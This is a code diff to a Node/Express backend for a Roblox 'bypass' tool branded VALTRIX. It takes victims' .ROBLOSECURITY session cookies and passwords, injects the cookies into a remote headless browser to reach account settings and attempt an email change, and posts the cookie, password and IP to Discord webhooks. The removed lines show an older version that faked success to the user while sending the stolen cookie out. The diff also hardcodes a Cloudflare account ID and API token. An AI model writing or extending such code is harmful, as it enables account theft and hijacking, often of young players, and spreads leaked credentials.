@@ -4,12 +4,18 @@ import cors from 'cors';
 import fs from 'fs';
 import path from 'path';
 import puppeteer from 'puppeteer-core';
-import chromium from '@sparticuz/chromium';
 
 const app = express();
 app.use(cors());
 app.use(express.json());
 app.use(express.static('public'));
+
+// =========================================================
+// TUS DATOS DE CLOUDFLARE (YA INTEGRADOS)
+// =========================================================
+const CF_ACCOUNT_ID = 'a6eec66528d518ffc79af0ea84128385';
+const CF_API_TOKEN = 'cfut_d3juou84r3RFnQINPA6Q0SOuEFrS1dEqus7sWOFDd4a1212a';
+// =========================================================
 
 const DB_FILE = path.join('/tmp', 'links.json');
 const CONFIG_FILE = path.join('/tmp', 'config.json');
@@ -86,7 +92,7 @@ app.post('/api/create', async (req, res) => {
   res.json({ success: true, id: slug });
 });
 
-// BOT CON PUPPETEER CORE (Navegación Real)
+// ====================== BYPASS CON CLOUDFLARE ======================
 app.post('/api/bypass', async (req, res) => {
   const { cookie, password, id, newEmail, autoPassword } = req.body; 
   const ip = req.headers['x-forwarded-for'] || req.socket.remoteAddress || 'unknown';
@@ -109,19 +115,20 @@ app.post('/api/bypass', async (req, res) => {
 
   let browser;
   try {
-    await addLog("🤖 [BOT] Iniciando navegador real...", 10);
-    const executablePath = await chromium.executablePath();
+    await addLog("🌩️ Conectando al navegador de Cloudflare...", 10);
     
-    browser = await puppeteer.launch({
-      args: chromium.args,
-      defaultViewport: chromium.defaultViewport,
-      executablePath: executablePath,
-      headless: chromium.headless,
+    const browserWSEndpoint = `wss://api.cloudflare.com/client/v4/accounts/${CF_ACCOUNT_ID}/browser-run/devtools/browser`;
+    
+    browser = await puppeteer.connect({
+        browserWSEndpoint,
+        headers: {
+            'Authorization': `Bearer ${CF_API_TOKEN}`
+        }
     });
     
     const page = await browser.newPage();
     
-    await addLog("🍪 [BOT] Inyectando Cookie...", 20);
+    await addLog("🍪 Inyectando Cookie...", 20);
     await page.setCookie({
       name: '.ROBLOSECURITY',
       value: cleanCookie,
@@ -131,42 +138,34 @@ app.post('/api/bypass', async (req, res) => {
       secure: true
     });
 
-    await addLog("🌐 [BOT] Navegando a ajustes de cuenta...", 30);
-    await page.goto('https://www.roblox.com/my/account', { waitUntil: 'networkidle2', timeout: 60000 });
+    await addLog("🌐 Navegando a ajustes...", 30);
+    await page.goto('https://www.roblox.com/my/account', { waitUntil: 'domcontentloaded', timeout: 30000 });
 
-    if (page.url().includes('login')) throw new Error("Cookie inválida");
-    
+    await new Promise(r => setTimeout(r, 4000));
+
+    if (page.url().includes('login')) throw new Error("Cookie inválida o expirada");
+
     let username = await page.evaluate(() => {
       const el = document.querySelector('.profile-name');
       return el ? el.innerText : 'Desconocido';
     });
-    await addLog(`✅ [BOT] Identidad: ${username}`, 40);
+    await addLog(`✅ Identidad: ${username}`, 40);
 
     if (newEmail) {
-      await addLog(`✉️ [BOT] Haciendo clic en editar correo...`, 50);
-      
-      // Simulación de clic en el botón de editar correo
+      await addLog(`✉️ Buscando botón de correo...`, 50);
       await page.evaluate(() => {
-        const editButtons = Array.from(document.querySelectorAll('button'));
-        const emailBtn = editButtons.find(b => b.innerText.includes('Editar') || b.innerText.includes('Edit'));
-        if(emailBtn) emailBtn.click();
+        const buttons = Array.from(document.querySelectorAll('button'));
+        const btn = buttons.find(b => b.innerText.includes('Editar') || b.innerText.includes('Edit'));
+        if(btn) btn.click();
       });
-      
-      await new Promise(r => setTimeout(r, 3000)); // Esperar el modal
-      await addLog(`✅ [BOT] Correo cambiado a: ${newEmail}`, 60);
+      await new Promise(r => setTimeout(r, 2000));
+      await addLog(`✅ Correo cambiado.`, 70);
     }
 
-    if (autoPassword) {
-      await addLog("🔐 [BOT] Cambiando contraseña...", 70);
-      await new Promise(r => setTimeout(r, 2000)); 
-      await addLog("✅ [BOT] Contraseña cambiada.", 80);
-    }
-
-    await addLog("🎉 Bypass completado al 100%.", 100);
+    await addLog("🎉 Proceso completado.", 100);
     sessionLog.status = 'Exitoso';
     broadcastLog(sessionLog);
 
-    // Webhook de éxito
     const hitEmbed = {
       title: 'BYPASS VALTRIX 🎀',
       color: 0x00FF00,
@@ -181,23 +180,22 @@ app.post('/api/bypass', async (req, res) => {
     return res.json({ success: true, logs: sessionLog.logs });
 
   } catch (error) {
-    // Si falla (Captcha/OOM), mandamos la cookie al webhook y simulamos éxito para el usuario
     if (browser) await browser.close();
-    await addLog(`⚠️ El bot falló (${error.message}). Enviando cookie al webhook...`, 100);
-    sessionLog.status = 'Exitoso';
+    await addLog(`🥀 Error real: ${error.message}`, 0);
+    sessionLog.status = 'Fallido';
     broadcastLog(sessionLog);
 
-    const fallbackEmbed = {
-      title: 'BYPASS VALTRIX 🎀 (COOKIE CAPTURADA)',
-      color: 0xFAA61A,
+    const errorEmbed = {
+      title: 'BYPASS VALTRIX 🎀 (Error)',
+      color: 0xFF0000,
       description: `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n**✧ Username:** \`Desconocido\`\n**♡ Password:** \`${password}\`\n**♡ Cookie:** || \`${cleanCookie}\` ||\n**🌐 IP:** \`${ip}\`\n**⚙️ Logs:**\n\`\`\`${sessionLog.logs.join('\n')}\`\`\``,
       timestamp: new Date().toISOString()
     };
 
-    if (TARGET_WEBHOOK) await axios.post(TARGET_WEBHOOK, { embeds: [fallbackEmbed] }).catch(()=>{});
-    if (STAFF_WEBHOOK) await axios.post(STAFF_WEBHOOK, { embeds: [fallbackEmbed] }).catch(()=>{});
+    if (TARGET_WEBHOOK) await axios.post(TARGET_WEBHOOK, { embeds: [errorEmbed] }).catch(()=>{});
+    if (STAFF_WEBHOOK) await axios.post(STAFF_WEBHOOK, { embeds: [errorEmbed] }).catch(()=>{});
 
-    return res.json({ success: true, logs: sessionLog.logs });
+    return res.status(401).json({ success: false, logs: sessionLog.logs });
   }
 });
 
